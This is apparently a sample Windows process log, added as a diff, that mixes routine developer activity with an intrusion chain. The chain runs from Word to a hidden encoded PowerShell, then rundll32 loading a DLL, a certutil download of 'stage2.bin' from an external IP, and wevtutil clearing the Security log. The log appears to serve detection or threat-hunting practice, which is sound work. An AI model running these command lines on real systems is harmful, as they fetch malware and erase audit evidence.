@@ -1,0 +1,28 @@
+2026-12-30T03:00:04Z host=WIN-SRV-17 user=j.patel pid=1803 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:00:41Z host=WIN-SRV-17 user=j.patel pid=1847 parent=code.exe proc=python.exe signer=PythonSoftware status=OK project=db-gateway
+2026-12-30T03:01:16Z host=WIN-SRV-17 user=j.patel pid=1874 parent=explorer.exe proc=Teams.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:01:49Z host=WIN-SRV-17 user=j.patel pid=1912 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:02:25Z host=WIN-SRV-17 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:03:00Z host=WIN-SRV-17 user=j.patel pid=1968 parent=explorer.exe proc=OneDrive.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:03:41Z host=WIN-SRV-17 user=j.patel pid=1999 parent=code.exe proc=git.exe signer=GitForWindows status=OK project=db-gateway
+2026-12-30T03:04:13Z host=WIN-SRV-17 user=j.patel pid=2022 parent=services.exe proc=svchost.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:04:49Z host=WIN-SRV-17 user=j.patel pid=2071 parent=explorer.exe proc=OUTLOOK.EXE signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:05:27Z host=WIN-SRV-17 user=j.patel pid=2099 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:06:04Z host=WIN-SRV-17 user=j.patel pid=2116 parent=services.exe proc=svchost.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:06:36Z host=WIN-SRV-17 parent=helpdesk_script.ps1 proc=whoami.exe signer=Microsoft args="/user"
+2026-12-30T03:07:17Z host=WIN-SRV-17 user=j.patel pid=2183 parent=explorer.exe proc=OUTLOOK.EXE signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:07:51Z host=WIN-SRV-17 user=j.patel pid=2219 parent=code.exe proc=node.exe signer=OpenJS status=OK project=db-gateway
+2026-12-30T03:08:28Z host=WIN-SRV-17 user=j.patel pid=2253 parent=explorer.exe proc=OUTLOOK.EXE signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:09:03Z host=WIN-SRV-17 user=j.patel pid=2266 parent=code.exe proc=python.exe signer=PythonSoftware status=OK project=db-gateway
+2026-12-30T03:09:36Z host=WIN-SRV-17 parent=winword.exe proc=powershell.exe args="-nop -w hidden -enc <redacted_blob>"
+2026-12-30T03:10:12Z host=WIN-SRV-17 parent=powershell.exe proc=rundll32.exe args="C:\ProgramData\helper.dll,Start"
+2026-12-30T03:10:50Z host=WIN-SRV-17 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:11:24Z host=WIN-SRV-17 parent=cmd.exe proc=certutil.exe args="-urlcache -split -f http://91.214.124.97/stage2.bin"
+2026-12-30T03:12:05Z host=WIN-SRV-17 user=j.patel pid=2425 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:12:36Z host=WIN-SRV-17 parent=cmd.exe proc=wevtutil.exe args="wevtutil cl Security"
+2026-12-30T03:13:13Z host=WIN-SRV-17 user=j.patel pid=2490 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:13:52Z host=WIN-SRV-17 user=j.patel pid=2522 parent=services.exe proc=svchost.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:14:25Z host=WIN-SRV-17 user=j.patel pid=2546 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:15:00Z host=WIN-SRV-17 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:15:40Z host=WIN-SRV-17 user=j.patel pid=2622 parent=services.exe proc=TiWorker.exe signer=Microsoft status=OK project=db-gateway
+2026-12-30T03:16:17Z host=WIN-SRV-17 user=j.patel pid=2653 parent=services.exe proc=TiWorker.exe signer=Microsoft status=OK project=db-gateway
